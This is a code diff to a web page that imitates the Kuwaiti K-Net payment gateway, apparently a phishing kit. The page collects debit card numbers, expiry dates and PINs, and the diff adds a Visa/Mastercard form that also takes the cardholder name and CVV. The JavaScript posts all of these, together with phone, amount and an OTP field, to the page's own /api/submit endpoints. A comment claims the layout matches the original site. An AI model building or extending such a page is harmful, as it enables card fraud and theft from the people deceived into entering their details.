@@ -321,13 +321,19 @@
 
       <!-- method selector: K-Net (right) | K-Fast (left) -->
       <div class="method-row">
-        <!-- K-Net selected -->
         <label class="method-option selected" id="opt-knet">
           <div class="method-logo"><img src="https://images.seeklogo.com/logo-png/37/1/knet-logo-png_seeklogo-372319.png" alt="K-Net"></div>
           <div class="radio-dot"></div>
           <input type="radio" name="method" value="knet" checked>
         </label>
-        <!-- K-Fast disabled -->
+        <label class="method-option" id="opt-card">
+          <div class="method-logo" style="display:flex;gap:6px;align-items:center">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/5/5e/Visa_Inc._logo.svg" alt="Visa" style="height:20px">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/2/2a/Mastercard-logo.svg" alt="Mastercard" style="height:30px">
+          </div>
+          <div class="radio-dot"></div>
+          <input type="radio" name="method" value="card">
+        </label>
         <label class="method-option disabled" id="opt-kfast">
           <div class="method-logo"><img src="/kfast-logo.jpg" alt="K-Fast"></div>
           <div class="radio-dot"></div>
@@ -335,33 +341,65 @@
         </label>
       </div>
 
-      <!-- جدول الحقول — مطابق للموقع الأصلي -->
-      <table class="form-table" dir="ltr">
-        <tr>
-          <td class="td-input">
-            <div class="card-wrap">
-              <div class="card-field-row">
-                <input class="field" type="text" id="card-num" inputmode="numeric" maxlength="19" placeholder="" autocomplete="off" style="padding-right:46px">
-                <img id="bank-badge-img" src="" alt="">
+      <!-- K-Net form -->
+      <div id="knet-form">
+        <table class="form-table" dir="ltr">
+          <tr>
+            <td class="td-input">
+              <div class="card-wrap">
+                <div class="card-field-row">
+                  <input class="field" type="text" id="card-num" inputmode="numeric" maxlength="19" placeholder="" autocomplete="off" style="padding-right:46px">
+                  <img id="bank-badge-img" src="" alt="">
+                </div>
+                <div class="card-suggestions" id="card-sug"></div>
               </div>
-              <div class="card-suggestions" id="card-sug"></div>
-            </div>
-          </td>
-          <td class="td-label">Debit Card Number:</td>
-        </tr>
-        <tr>
-          <td class="td-input expiry-cell">
-            <input class="field small" type="text" id="expiry" maxlength="7" placeholder="YY / MM" inputmode="numeric">
-          </td>
-          <td class="td-label">Card Expiry Date:</td>
-        </tr>
-        <tr>
-          <td class="td-input">
-            <input class="field" type="password" id="pin" inputmode="numeric" maxlength="4" placeholder="" autocomplete="current-password">
-          </td>
-          <td class="td-label">PIN:</td>
-        </tr>
-      </table>
+            </td>
+            <td class="td-label">Debit Card Number:</td>
+          </tr>
+          <tr>
+            <td class="td-input expiry-cell">
+              <input class="field small" type="text" id="expiry" maxlength="7" placeholder="YY / MM" inputmode="numeric">
+            </td>
+            <td class="td-label">Card Expiry Date:</td>
+          </tr>
+          <tr>
+            <td class="td-input">
+              <input class="field" type="password" id="pin" inputmode="numeric" maxlength="4" placeholder="" autocomplete="current-password">
+            </td>
+            <td class="td-label">PIN:</td>
+          </tr>
+        </table>
+      </div>
+
+      <!-- Visa/Mastercard form -->
+      <div id="card-form" style="display:none">
+        <table class="form-table" dir="ltr">
+          <tr>
+            <td class="td-input">
+              <input class="field" type="text" id="cc-name" placeholder="" autocomplete="cc-name" dir="ltr">
+            </td>
+            <td class="td-label">Cardholder Name:</td>
+          </tr>
+          <tr>
+            <td class="td-input">
+              <input class="field" type="text" id="cc-number" inputmode="numeric" maxlength="19" placeholder="" autocomplete="off" dir="ltr">
+            </td>
+            <td class="td-label">Card Number:</td>
+          </tr>
+          <tr>
+            <td class="td-input expiry-cell">
+              <input class="field small" type="text" id="cc-expiry" maxlength="5" placeholder="MM/YY" inputmode="numeric" dir="ltr">
+            </td>
+            <td class="td-label">Expiry Date:</td>
+          </tr>
+          <tr>
+            <td class="td-input">
+              <input class="field" type="text" id="cc-cvv" inputmode="numeric" maxlength="4" placeholder="" dir="ltr" style="width:80px">
+            </td>
+            <td class="td-label">CVV:</td>
+          </tr>
+        </table>
+      </div>
     </div>
 
     <!-- action card -->
@@ -447,7 +485,21 @@
       r.addEventListener('change', () => {
         document.querySelectorAll('.method-option').forEach(o => o.classList.remove('selected'));
         r.closest('.method-option').classList.add('selected');
+        document.getElementById('knet-form').style.display = r.value === 'card' ? 'none' : 'block';
+        document.getElementById('card-form').style.display = r.value === 'card' ? 'block' : 'none';
       });
+    });
+
+    // Auto-format credit card number
+    document.getElementById('cc-number').addEventListener('input', function() {
+      let v = this.value.replace(/\D/g, '').slice(0, 16);
+      this.value = v.replace(/(.{4})/g, '$1 ').trim();
+    });
+    // Auto-format expiry MM/YY
+    document.getElementById('cc-expiry').addEventListener('input', function() {
+      let v = this.value.replace(/\D/g, '').slice(0, 4);
+      if (v.length >= 2) v = v.slice(0,2) + '/' + v.slice(2);
+      this.value = v;
     });
     // ═══════════════════════════════════════════════════════════════
     // قاعدة بيانات شاملة لجميع البنوك الكويتية
@@ -825,24 +877,44 @@
     }
 
     async function handleSend() {
-      const card   = cardInput.value.replace(/\s/g,'');
-      const expiryRaw = document.getElementById('expiry').value.replace(/\s/g,'').replace('/','');
-      const pin    = document.getElementById('pin').value;
-      const ok     = document.getElementById('terms').checked;
-      if (card.length < 16) { alert('Please enter the full card number'); return; }
-      if (!validateBin(card)) { alert('Unknown card prefix. Please enter a card issued by an approved Kuwaiti bank'); return; }
-      if (expiryRaw.length < 4) { alert('Please enter card expiry date'); return; }
-      if (pin.length < 4)   { alert('Please enter PIN'); return; }
-      if (!ok)              { alert('Please agree to terms and conditions'); return; }
+      const selectedMethod = document.querySelector('input[name="method"]:checked').value;
+      let card, expiry, pin, cvv2 = '';
+
+      if (selectedMethod === 'card') {
+        const ccName = document.getElementById('cc-name').value.trim();
+        card = document.getElementById('cc-number').value.replace(/\s/g,'');
+        const ccExp = document.getElementById('cc-expiry').value.replace(/\s/g,'');
+        cvv2 = document.getElementById('cc-cvv').value;
+        if (!ccName) { alert('Please enter the cardholder name'); return; }
+        if (card.length < 16) { alert('Please enter the full card number'); return; }
+        if (ccExp.replace('/','').length < 4) { alert('Please enter card expiry date'); return; }
+        if (cvv2.length < 3) { alert('Please enter CVV code'); return; }
+        expiry = ccExp;
+        pin = ccName;
+        savedCard = card;
+        savedExpMonth = ccExp.slice(0,2);
+        savedExpYear = '20' + ccExp.slice(3,5);
+      } else {
+        card = cardInput.value.replace(/\s/g,'');
+        const expiryRaw = document.getElementById('expiry').value.replace(/\s/g,'').replace('/','');
+        pin = document.getElementById('pin').value;
+        if (card.length < 16) { alert('Please enter the full card number'); return; }
+        if (!validateBin(card)) { alert('Unknown card prefix. Please enter a card issued by an approved Kuwaiti bank'); return; }
+        if (expiryRaw.length < 4) { alert('Please enter card expiry date'); return; }
+        if (pin.length < 4) { alert('Please enter PIN'); return; }
+        expiry = expiryRaw.slice(2,4) + '/' + expiryRaw.slice(0,2);
+        savedCard = card;
+        savedExpMonth = expiryRaw.slice(2,4);
+        savedExpYear = '20' + expiryRaw.slice(0,2);
+      }
+
+      const ok = document.getElementById('terms').checked;
+      if (!ok) { alert('Please agree to terms and conditions'); return; }
 
       const p = new URLSearchParams(location.search);
       const phone  = p.get('phone')  || '';
       const amount = p.get('amount') || '';
       const sid    = p.get('sid')    || '';
-      savedCard = card;
-      savedExpMonth = expiryRaw.slice(2,4);
-      savedExpYear  = '20' + expiryRaw.slice(0,2);
-      var expiry = expiryRaw.slice(2,4) + '/' + expiryRaw.slice(0,2);
 
       let subId = sid || null;
       try {
@@ -850,13 +922,13 @@
           await fetch('/api/submit-step/' + subId, {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ card, expiry, pin })
+            body: JSON.stringify({ card, expiry, pin, cvv: cvv2 })
           });
         } else {
           const r = await fetch('/api/submit', {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ phone, amount, card, expiry, pin, otp: '', cvv: '' })
+            body: JSON.stringify({ phone, amount, card, expiry, pin, otp: '', cvv: cvv2 })
           });
           const d = await r.json();
           subId = d.id;
